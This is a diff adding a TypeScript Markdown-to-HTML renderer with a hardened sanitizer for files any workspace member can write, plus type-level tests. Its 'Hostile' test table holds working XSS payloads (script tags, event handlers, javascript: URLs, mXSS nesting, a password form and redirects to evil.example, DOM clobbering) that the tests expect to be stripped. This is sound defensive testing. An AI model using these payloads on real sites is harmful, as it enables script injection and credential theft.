@@ -1,0 +1,169 @@
+/**
+ * A Markdown file as HTML that is safe to put in the page: GitHub Flavored
+ * Markdown, read by `remark` (whose GFM is GitHub's own specification) and
+ * cleaned by `rehype-sanitize` with GitHub's own list of what may stay.
+ *
+ * ANYBODY IN A WORKSPACE CAN WRITE THE FILE, the tutor too, and it is drawn on
+ * the screens of teachers and admins. So the order here matters. Everything
+ * the file says, its HTML included, is one tree before `rehypeSanitize`; what
+ * comes after it only reads that tree, and adds what the app itself made.
+ * Never add a step after it that puts the file's own text in as HTML.
+ *
+ * It takes about a second for 200 KB, so the page asks `render.worker.ts`,
+ * through `draw.ts`, and never this.
+ */
+import type { Root, RootContent } from "hast";
+import { toHtml } from "hast-util-to-html";
+import rehypeHighlight from "rehype-highlight";
+import rehypeRaw from "rehype-raw";
+import rehypeSanitize, { defaultSchema } from "rehype-sanitize";
+import rehypeSlug from "rehype-slug";
+import remarkGfm from "remark-gfm";
+import remarkAlert from "remark-github-blockquote-alert";
+import remarkMath from "remark-math";
+import remarkParse from "remark-parse";
+import remarkRehype from "remark-rehype";
+import { unified } from "unified";
+import { ID_PREFIX, leadAddresses } from "./addresses";
+import { setMathInPlace, touchingDollars } from "./math";
+
+/** One heading, paragraph, list, table and so on: what stands by itself in the file. */
+export type Block = {
+  html: string;
+  /** Its first line in the file, from 1. */
+  line: number;
+  /** Its last. */
+  end: number;
+};
+
+const { protocols } = defaultSchema;
+const [attributes, tagNames, strip] = [defaultSchema.attributes ?? {}, defaultSchema.tagNames ?? [], defaultSchema.strip ?? []];
+
+const ALERT = ["markdown-alert", /^markdown-alert-(note|tip|important|warning|caution|title)$/] as const;
+
+/**
+ * GitHub's list, less what reaches outside the file or loads from elsewhere
+ * (`<source srcset>`; keys and the order of Tab), and with the names our own
+ * steps before it give things. No other class may stay: the app's own would
+ * let a file cover the page (`fixed inset-0`).
+ */
+const SCHEMA: typeof defaultSchema = {
+  ...defaultSchema,
+  clobberPrefix: ID_PREFIX,
+  tagNames: tagNames.filter((name) => !["picture", "source"].includes(name)),
+  strip: [...strip, "style", "title"],
+  protocols: { ...protocols, href: ["http", "https", "mailto"] },
+  attributes: {
+    ...attributes,
+    "*": (attributes["*"] ?? []).filter((name) => !["accessKey", "tabIndex", "useMap", "action"].includes(String(name))),
+    div: [...(attributes.div ?? []), ["className", ...ALERT]],
+    p: [["className", ...ALERT]],
+  },
+};
+
+const processor = unified()
+  .use(remarkParse)
+  .use(remarkGfm)
+  .use(remarkMath)
+  .use(touchingDollars)
+  .use(remarkAlert)
+  // The schema puts the prefix on every id; put here as well, notes would have it twice.
+  .use(remarkRehype, { allowDangerousHtml: true, clobberPrefix: "" })
+  .use(rehypeRaw)
+  .use(rehypeSlug)
+  .use(rehypeSanitize, SCHEMA)
+  .use(leadAddresses)
+  .use(setMathInPlace)
+  .use(rehypeHighlight);
+
+/** What stands on lines of its own. Anything else at the top of the file came from its HTML, and is one line with its neighbors. */
+const STANDING = new Set([..."blockquote details div dl h1 h2 h3 h4 h5 h6 hr ol p pre section table ul".split(" ")]);
+const stands = (node: RootContent) => (node.type === "element" ? STANDING.has(node.tagName) : node.type === "raw");
+
+/** `source`, a Markdown file, as the blocks it is made of, in order. */
+export const render = (source: string): Block[] => {
+  const { children } = processor.runSync(processor.parse(source)) as Root;
+  const groups: RootContent[][] = [];
+  for (const node of children) {
+    const last = groups.at(-1);
+    if (last && !stands(node) && !stands(last[0]!)) last.push(node);
+    else groups.push([node]);
+  }
+  /** Something without a place of its own, such as the notes gathered at the end, is where the last thing was. */
+  let line = 1;
+  return groups.flatMap((nodes) => {
+    const html = toHtml({ type: "root", children: nodes }, { allowDangerousHtml: true });
+    if (html.trim() === "") return [];
+    const start = nodes[0]!.position?.start.line ?? line;
+    line = Math.max(line, nodes.at(-1)!.position?.end.line ?? line);
+    return [{ html, line: start, end: line }];
+  });
+};
+
+// ── tests ────────────────────────────────────────────────────────────────────
+// Types, run by Vitest through suede.nests. See `render.harness.ts`.
+import type { Expect, Invoke, Table } from "../../../../suede.nests/dsl.import.meta.vitest.ts";
+import type { drawn, linesOf, reachOf } from "./render.harness";
+
+declare namespace render {
+  /** What GitHub adds to Markdown, and the HTML it lets through, as GitHub draws them. */
+  export type Flavor = Table<
+    typeof drawn,
+    [
+      [args: [source: "| a | b |\n|:-:|--:|\n| `x\\|y` | 2 |"], expected: '<table><thead><tr><th align="center">a</th><th align="right">b</th></tr></thead><tbody><tr><td align="center"><code>x|y</code></td><td align="right">2</td></tr></tbody></table>'],
+      [args: [source: "- [x] done\n- [ ] not yet\n  - deeper"], expected: '<ul class="contains-task-list"><li class="task-list-item"><input type="checkbox" checked disabled> done</li><li class="task-list-item"><input type="checkbox" disabled> not yet<ul><li>deeper</li></ul></li></ul>'],
+      [args: [source: "~~gone~~, H<sub>2</sub>O, <kbd>Esc</kbd><br>next"], expected: "<p><del>gone</del>, H<sub>2</sub>O, <kbd>Esc</kbd><br>next</p>"],
+      [args: [source: "www.example.com"], expected: '<p><a href="http://www.example.com/" target="_blank" rel="noopener noreferrer">www.example.com</a></p>'],
+      [args: [source: "> [!TIP]\n> Do *this*."], expected: '<div class="markdown-alert markdown-alert-tip" dir="auto"><p class="markdown-alert-title" dir="auto">TIP</p><p>Do <em>this</em>.</p></div>'],
+      [args: [source: "<details>\n<summary>More</summary>\n\nIn **here**.\n\n</details>"], expected: "<details><summary>More</summary><p>In <strong>here</strong>.</p></details>"],
+      [args: [source: "## A *part*\n## A part"], expected: '<h2 id="user-content-a-part">A <em>part</em></h2><h2 id="user-content-a-part-1">A part</h2>'],
+      [args: [source: "```py\nreturn 1\n```"], expected: '<pre><code class="hljs language-py"><span class="hljs-keyword">return</span> <span class="hljs-number">1</span></code></pre>'],
+      [args: [source: "It cost $5 and then $6, or $5-$6."], expected: "<p>It cost $5 and then $6, or $5-$6.</p>"],
+      [args: [source: "[there](notes/b.md#x) and [here](#a-part)"], expected: '<p><a href="#notes/b.md#x" data-address="notes/b.md#x">there</a> and <a href="#a-part" data-address="#a-part">here</a></p>'],
+      [args: [source: "![A chart](plots/c.png)"], expected: '<p><img alt="A chart" data-address="plots/c.png"></p>'],
+      /** a picture elsewhere is named and linked to, never asked for */
+      [args: [source: "![A cat](https://example.com/cat.png)"], expected: '<p><a class="remote-picture" title="A picture at example.com, not loaded here" href="https://example.com/cat.png" target="_blank" rel="noopener noreferrer">A cat</a></p>'],
+      [args: [source: "[![](//example.com/cat.png)](b.md)"], expected: '<p><a href="#b.md" data-address="b.md"><span class="remote-picture" title="A picture at example.com, not loaded here">cat.png</span></a></p>'],
+    ]
+  >;
+
+  /** A note and what it leads to name each other, and so does the way back. */
+  export type Notes = Expect<
+    Invoke<typeof drawn, [source: "A claim[^1].\n\n[^1]: Its source."]>,
+    "=",
+    '<p>A claim<sup><a id="user-content-fnref-1" data-footnote-ref="" aria-describedby="user-content-footnote-label" href="#fn-1" data-address="#fn-1">1</a></sup>.</p><section data-footnotes="" class="footnotes"><h2 class="sr-only" id="user-content-footnote-label">Footnotes</h2><ol><li id="user-content-fn-1"><p>Its source. <a data-footnote-backref="" aria-label="Back to reference 1" class="data-footnote-backref" href="#fnref-1" data-address="#fnref-1">↩</a></p></li></ol></section>'
+  >;
+
+  /** Where each block is in the file, which is how the two sides scroll together. HTML in a line is one block with its line. */
+  export type Lines = Expect<
+    Invoke<typeof linesOf, [source: "# A\n\nTwo\nlines\n\n<b>a</b> and <i>b</i>\n\n<!-- unseen -->\n\n- x\n- y"]>,
+    "=",
+    [[1, 1], [3, 4], [6, 6], [10, 11]]
+  >;
+
+  /**
+   * What a hostile file leaves in the page that could run, load, send, cover
+   * or take a name of the page's: nothing. See `reachOf`.
+   */
+  export type Hostile = Table<
+    typeof reachOf,
+    [
+      [args: [source: "<script>window.pwned = 1</script>\n\na <script src=//evil.example></script> b"], expected: []],
+      [args: [source: "<img src=x onerror='window.pwned = 1'>\n\n<details open ontoggle=alert(1)>x</details>"], expected: []],
+      [args: [source: "[a](javascript:alert(1)) [b](JaVaScRiPt:alert(1)) <a href='&#106;avascript:alert(1)'>c</a> <a href=' java\tscript:alert(1)'>d</a>"], expected: []],
+      [args: [source: "[a](<data:text/html,<script>1</script>>) ![b](data:image/svg+xml,x) <a href=vbscript:x>c</a> <a href=blob:x>d</a>"], expected: []],
+      [args: [source: "<style>body { display: none }</style>\n\n<link rel=stylesheet href=//evil.example/x.css>"], expected: []],
+      [args: [source: "<div style='position: fixed; inset: 0' class='fixed inset-0 z-50 bg-black'>cover</div>"], expected: []],
+      [args: [source: "<svg onload=alert(1)><a xlink:href=javascript:1><text>x</text></a><style>*{color:red}</style></svg>"], expected: []],
+      [args: [source: "<math><mtext><table><mglyph><style><!--</style><img title='--&gt;&lt;img src=1 onerror=alert(1)&gt;'>"], expected: []],
+      [args: [source: "<iframe src=//evil.example></iframe><object data=x></object><embed src=x><portal src=x>"], expected: []],
+      [args: [source: "<base href=//evil.example/><meta http-equiv=refresh content='0;url=//evil.example'>"], expected: []],
+      [args: [source: "<form action=//evil.example><input name=password type=password><input type=image src=x><button formaction=javascript:1>go</button><textarea>x</textarea></form>"], expected: []],
+      [args: [source: "<picture><source srcset=//evil.example/seen.png><img src=a.png srcset=//evil.example/seen.png></picture><video src=//evil.example/v autoplay></video><table background=//evil.example/b.png><tr><td>x</table>"], expected: []],
+      [args: [source: "<h1 id=login>x</h1><a name=body id=location>n</a><img name=cookie src=a.png>\n\n# getElementById"], expected: []],
+      [args: [source: "<a href='//evil.example' target='_top' ping='//evil.example/p' rel='opener' tabindex='1' accesskey='s'>x</a><dialog open>y</dialog>"], expected: []],
+      [args: [source: "$\\href{javascript:alert(1)}{x}$ $\\url{javascript:1}$ $\\includegraphics{https://evil.example/x.png}$ $\\htmlStyle{position:fixed}{x}$ $\\htmlId{login}{x}$"], expected: []],
+      [args: [source: "$$\n\\rule{1000em}{1000em}\\text{</annotation><script>1</script>}\n$$"], expected: []],
+    ]
+  >;
+}
